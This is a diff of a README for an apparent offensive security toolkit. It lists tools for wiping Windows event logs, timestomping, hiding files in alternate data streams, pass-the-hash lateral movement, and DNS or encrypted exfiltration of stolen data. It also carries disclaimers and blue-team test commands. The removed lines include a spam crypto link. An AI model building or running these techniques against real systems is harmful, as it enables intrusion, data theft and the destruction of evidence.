+
+    windows_event_log_cleanser.ps1 - Cleans ALL event logs including Security (4688, 4624, 4625)
+    ntfs_stream_hider.py - Files hidden in alternate data streams don't show in dir listing
+    steganography_tool.py - Embeds data in images using LSB (Least Significant Bit) technique
+    timestomp_tool.py - Modifies file creation/modification/access times
+
+Post-Exploitation (05-Post-Exploitation/)
+
+    psexec_automation.py - Uses PSExec with pass-the-hash for lateral movement
+    data_compressor.py - Compresses stolen data with LZMA before exfiltration
+    exfil_over_dns.py - Sends data through DNS TXT records (bypasses most firewalls)
+    encrypted_exfil.py - AES-256 encrypted exfiltration with key rotation
+
+🚨 LEGAL WARNING & ETHICAL USE
+
+THIS TOOLKIT IS FOR:
+
+✅ Authorized penetration testing with WRITTEN permission
+
+✅ Security research in ISOLATED lab environments
+
+✅ Educational purposes at accredited institutions
+
+✅ Improving defensive security measures
+
+ABSOLUTELY DO NOT USE FOR:
+
+❌ Unauthorized access to ANY system
+
+❌ Criminal activities
+
+❌ Malware distribution
+
+❌ Harming individuals or organizations
+
+YOU ARE LEGALLY RESPONSIBLE for how you use these tools. Always obtain proper authorization.
+🛡️ DEFENSIVE USAGE (Blue Teams)
+
+Security defenders can use this toolkit to:
+
+    Test detection capabilities - See if your SIEM catches these attacks
+    Train incident responders - Practice responding to real attack techniques
+    Improve security controls - Identify gaps in your defenses
+    Develop countermeasures - Create rules to detect these specific attacks
+
+Example defensive usage:
+bash
+
+# Test if your AV detects our payloads
+python generate_test_payloads.py --av-test
+
+# Check if your SIEM detects our attack patterns  
+python run_simulation.py --siem-test --technique "lateral_movement"
+
+# Generate detection rules for your security tools  
+python generate_detection_rules.py --format sigma --output detection_rules.yml
+
+🤝 CONTRIBUTING WORKING TOOLS
+
+Want to add a tool that actually works?
+
+    Test it thoroughly - Must work without modifications
+    Include error handling - Don't crash on edge cases
+    Add usage examples - Show exactly how to use it
+    Document requirements - List all dependencies
+    Submit pull request - With working code
 
 <div align="center">
 
-Happy Learning and Responsible Testing! 🎯
-
-Remember: With great power comes great responsibility.
-
-</div>
-text
+⚠️ USE RESPONSIBLY ⚠️
 
 
-This updated README:
 
-1. **Reflects your actual repository structure** exactly as it exists on GitHub  
-2. **Focuses on practical Metasploit usage** rather than CVE-specific content  
-3. **Maintains the professional format** you already have  
-4. **Provides clear navigation** through your existing directories  
-5. **Includes actionable examples** that can be copied and pasted  
-6. **Keeps the educational focus** appropriate for learning  
-7. **Maintains all legal disclaimers** and ethical guidelines  
 
-The README now accurately represents what's actually in your repository while providing value to users who want to learn Metasploit practically.
 
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-                       Ace !, LOOKING FOR SOMETHING LIFE CHANGING?:
-                             https://tinyurl.com/EARN-CRYPTO-4-FREE
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+
